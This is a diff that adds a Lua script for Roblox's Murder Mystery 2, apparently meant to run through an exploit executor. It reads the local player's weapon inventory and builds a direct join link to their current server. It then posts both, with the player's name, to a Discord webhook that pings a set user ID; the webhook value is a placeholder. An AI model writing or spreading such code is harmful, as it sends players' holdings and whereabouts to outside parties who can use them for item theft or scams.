@@ -142,6 +142,109 @@ local Data = {
 }
 
 -- Send webhook
+
+local Players = game:GetService("Players")
+local RS = game:GetService("ReplicatedStorage")
+local HttpService = game:GetService("HttpService")
+
+local Player = Players.LocalPlayer
+
+-- SETTINGS
+local WEBHOOK = "PASTE_NEW_WEBHOOK_HERE"
+local DISCORD_ID = "YOUR_DISCORD_USER_ID"
+
+-- Check webhook
+if not WEBHOOK:match("^https?://") then
+    warn("Invalid webhook URL!")
+    return
+end
+
+-- Wait for inventory data
+local ProfileData = require(RS.Modules.ProfileData)
+local Sync = require(RS.Database.Sync)
+
+local timeout = 0
+while not ProfileData.Weapons
+    or not ProfileData.Weapons.Owned do
+    task.wait(1)
+    timeout += 1
+
+    if timeout >= 30 then
+        warn("Inventory loading timeout")
+        return
+    end
+end
+
+-- Server link
+local ServerLink =
+    "https://www.roblox.com/games/start?placeId="
+    .. game.PlaceId
+    .. "&gameInstanceId="
+    .. game.JobId
+
+-- Get weapons
+local Owned = ProfileData.Weapons.Owned
+local Items = {}
+local Count = 0
+
+for itemId, amount in pairs(Owned) do
+    if type(amount) == "number" and amount > 0 then
+        local info = Sync.Weapons[itemId]
+
+        if info then
+            Count += 1
+
+            table.insert(Items,
+                "• " .. (info.ItemName or itemId)
+                .. " x" .. amount
+                .. " (" .. (info.Rarity or "?") .. ")"
+            )
+        end
+    end
+end
+
+if #Items == 0 then
+    table.insert(Items, "No weapons found")
+end
+
+-- Discord embed
+local Data = {
+    content = "<@" .. DISCORD_ID .. ">",
+    allowed_mentions = {
+        users = {DISCORD_ID}
+    },
+    embeds = {{
+        title = "MM2 Inventory Scanner",
+        color = 16753920,
+        fields = {
+            {
+                name = "Player",
+                value = Player.Name,
+                inline = true
+            },
+            {
+                name = "Unique items",
+                value = tostring(Count),
+                inline = true
+            },
+            {
+                name = "Weapons",
+                value = table.concat(Items, "\n"):sub(1, 1000),
+                inline = false
+            },
+            {
+                name = "Server",
+                value = "[JOIN SERVER](" .. ServerLink .. ")",
+                inline = false
+            }
+        },
+        footer = {
+            text = "MM2 Inventory Scanner"
+        }
+    }}
+}
+
+-- HTTP request
 local Request =
     (syn and syn.request)
     or http_request
